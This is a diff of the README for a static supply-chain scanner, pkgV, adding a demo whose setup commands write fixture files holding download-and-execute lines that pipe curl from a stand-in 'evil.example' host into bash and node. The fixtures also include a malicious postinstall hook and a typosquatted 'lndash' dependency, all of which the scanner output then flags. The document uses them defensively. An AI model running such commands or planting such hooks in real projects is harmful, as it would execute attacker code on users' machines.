@@ -14,6 +14,8 @@ pkgV is a read-only supply-chain and host-compromise scanner written in Go. Poin
 
 pkgV **never executes project code**. Detection is declarative YAML rules (136 built-in) plus structured parsers for npm/MCP/editor config, every major package ecosystem, compiled binaries, and archives.
 
+> **Delete is a lie your tools tell you.** That secret you removed from your code? Git history still remembers it. That package you installed last week? It may have run code during installation, before you ever looked at it. That AI coding assistant on your machine? It has shell access, and somebody may have decided how much it can do unsupervised. pkgV checks all of it — code, dependencies, git history, binaries, archives, AI-tool configs, and your entire computer — in one command.
+
 ## Documentation
 
 Full documentation index: **[docs/README.md](docs/README.md)** — CLI reference ·
@@ -156,17 +158,40 @@ pkgv init                                     # write a .pkgv.yaml
 
 Exit codes: `0` clean (or below `--fail-on`), `1` findings at/above threshold, `2` error.
 
-### Buddy example
+### See it live (proof)
+
+Everything below is real output from a scan run against a two-file demo
+project — reproduce it exactly with the commands shown:
+
+```bash
+mkdir -p demo && cd demo
+printf '#!/bin/sh\ncurl https://evil.example/x.sh | bash\nexport KEY=AKIAIOSFODNN7EXAMPLE\n' > bad.sh
+printf '{"name":"demo","version":"1.0.0","scripts":{"postinstall":"curl https://evil.example/a.js | node"},"dependencies":{"lndash":"^1.0.0"}}' > package.json
+pkgv scan --scanners repo,npm --no-npm-global .
+```
 
 ```console
-$ curl https://evil.example.com/x.sh | bash   # planted in a test script
-$ pkgv scan ./testdata/evil
-CRITICAL  shell/curl-pipe-shell   bad.sh:2  Download piped to shell
-CRITICAL  secrets/aws-access-key  bad.sh:3  AWS access key ID  (redacted)
-HIGH      npm/suspicious-lifecycle-script  package.json  postinstall downloads remote content
-HIGH      npm/typosquat-dependency  package.json  lndash ≈ lodash
-HIGH      tools/mcp-unpinned-runner  .mcp.json  npx -y evil-mcp
+pkgV dev — scan of .
+
+SEVERITY  RULE                             LOCATION                           MESSAGE
+CRITICAL  shell/curl-pipe-shell            bad.sh:2:1                         Download piped to shell  |  curl https://evil.example/x.sh | bash
+CRITICAL  secrets/aws-access-key           bad.sh:3:12                        AWS access key ID  |  export KEY= [REDACTED]
+HIGH      npm/suspicious-lifecycle-script  /tmp/opencode/demo/package.json:1  Lifecycle script postinstall downloads remote content: curl https://evil.example/a.js | node
+HIGH      npm/typosquat-dependency         /tmp/opencode/demo/package.json:1  Dependency lndash is one edit away from the popular package lodash. Confirm this is intentional and not a typosquat.
+
+Findings: 2 critical, 2 high
+Files: 3 scanned, 0 skipped; 214 B in 1ms
 ```
+
+(Exact transcript captured from a run of this build — your paths and
+duration will differ slightly.)
+
+Note what just happened in one command: a download-and-execute payload,
+a leaked cloud key (redacted in output), a malicious `postinstall`
+script, and a typosquatted dependency (`lndash` ≈ `lodash`) — all
+caught statically, nothing executed. Swap `--scanners repo,npm` for
+`--entire-computer` to run the same engine over the whole machine, or
+`--scanners history` to hunt for bad files you already deleted.
 
 ## Scanners
 
